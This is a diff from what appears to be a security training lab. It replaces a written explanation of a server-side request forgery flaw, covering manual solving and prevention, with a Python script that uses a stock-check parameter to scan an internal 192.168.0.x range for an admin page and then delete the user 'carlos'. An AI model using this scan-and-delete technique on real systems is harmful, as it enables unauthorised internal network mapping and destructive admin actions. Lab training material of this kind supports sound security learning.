@@ -1,95 +1,47 @@
-==================================================
-SSRF Lab 2: Basic SSRF Against Another Back-End System
-==================================================
+import requests
+from concurrent.futures import ThreadPoolExecutor
 
-=======================
-WHAT THIS LAB IS ABOUT
-=======================
+base_url = input("Enter the lab URL: ").strip().rstrip("/")
+stock_url = f"{base_url}/product/stock"
 
-The shopping website has a stock check feature. The server fetches stock data from an internal system,
-using a URL the user controls through the stockApi parameter.
-An admin interface runs on port 8080 somewhere in the 192.168.0.X range, but we don't know which address.
-We make the server scan the range for us.
 
-Goal: find the admin interface on the internal network and use it to delete the user carlos.
+def stock_fetch(url):
+    """Send a URL through the stock checker. Returns None if the request fails."""
+    try:
+        return requests.post(stock_url, data={'stockApi': url}, timeout=5)
+    except requests.RequestException:
+        return None
 
-==============================
-HOW THE WEBSITE NORMALLY WORKS
-==============================
 
-When you click "Check stock", the browser sends stockApi with the URL of the internal stock service.
-The server requests that URL and returns the result to the page.
+def check_host(i):
+    """Return the last octet if the admin page answers at 192.168.0.<i>:8080."""
+    r = stock_fetch(f"http://192.168.0.{i}:8080/admin")
+    if r is not None and r.status_code == 200 and 'carlos' in r.text:
+        return i
+    return None
 
-=======================
- WHAT IS THE PROBLEM
-=======================
 
-The server accepts any URL in stockApi and requests it, without checking whether the destination is allowed.
-Internal hosts trust requests that come from the server, so the server can reach them for us.
 
-===========================
-THREE THINGS TO UNDERSTAND
-===========================
+print("[*] Scanning 192.168.0.1-255 on port 8080...")
+with ThreadPoolExecutor(max_workers=20) as executor:
+    hits = [h for h in executor.map(check_host, range(1, 256)) if h is not None]
 
-Internal IP range: 192.168.0.1 to 192.168.0.255 is a private network. Outside users can't reach it, but the server can.
-Port 8080: A common alternative web port. The admin interface listens here, so the URL must include it.
-Scanning: Changing the last octet through each value in the range finds the one host that answers at /admin.
-Other addresses either fail or return an error.
+if not hits:
+    print("[*] No admin interface found on port 8080 in the range.")
+    exit(1)
 
-======================================
-THE ATTACK
-======================================
+host = f"192.168.0.{hits[0]}"
+print(f"[*] Admin interface found at {host}:8080")
 
-First, we scan the range with:
 
-http://192.168.0.X:8080/admin
+delete = stock_fetch(f"http://{host}:8080/admin/delete?username=carlos")
+print(f"[*] Delete request status: {delete.status_code if delete is not None else 'failed'}")
 
-Each number from 1 to 255 is tried for X. Only one address returns a 200 response with the admin page.
 
-Then we send the delete request to that address:
+check = stock_fetch(f"http://{host}:8080/admin")
+if check is None or 'carlos' in check.text:
+    print("[*] Confirmation failed: carlos is still listed.")
+    exit(1)
 
-http://192.168.0.X:8080/admin/delete?username=carlos
-
-The server requests this URL from inside the network, which deletes carlos.
-
-============================
-HOW TO SOLVE IT MANUALLY
-============================
-
-Visit a product, click Check stock, and send the request to Burp Intruder.
-Set stockApi to http://192.168.0.1:8080/admin, mark the last octet as a payload position, and use a Numbers payload from 1 to 255 with step 1.
-Start the attack, sort by Status, and find the single 200 response.
-Send that request to Repeater and change stockApi to the delete URL with the same IP and port.
-The lab is solved when carlos is deleted.
-
-=========================
-WHAT THIS SCRIPT DOES
-=========================
-
-* It asks for the lab URL and builds the stock checker endpoint.
-* It scans 192.168.0.1 to 192.168.0.255 on port 8080 in parallel, requesting /admin through the stock checker.
-* It keeps the address that returns 200 and contains carlos, which is the admin page.
-* It sends the delete URL to that address through the same stock checker.
-* It fetches the admin page again and only reports success if carlos is gone.
-
-=============================
-WHY THIS HAPPENS
-=============================
-
-The server makes requests on behalf of the user, from inside the trusted network.
-Internal services that are not exposed to the internet often skip authentication, because they assume only trusted hosts can reach them.
-
-=============================
-HOW TO PREVENT THIS
-=============================
-
-Do not fetch URLs taken directly from user input. Use a fixed list of allowed backends that the server maps from an ID.
-Block requests to private IP ranges, localhost, and cloud metadata addresses before sending them.
-Require authentication on internal admin interfaces, rather than relying on network location to protect them.
-
-=============================
- KEY POINTS TO REMEMBER
-=============================
-SSRF can be used to scan an internal network, not just reach one known address.
-A 200 response in a scan is a strong signal that a service exists at that address.
-Never let a user choose the URL the server requests.
+print("[*] Confirmed: carlos is no longer listed in the admin interface.")
+print("[*] Check the lab banner to confirm it is solved.")
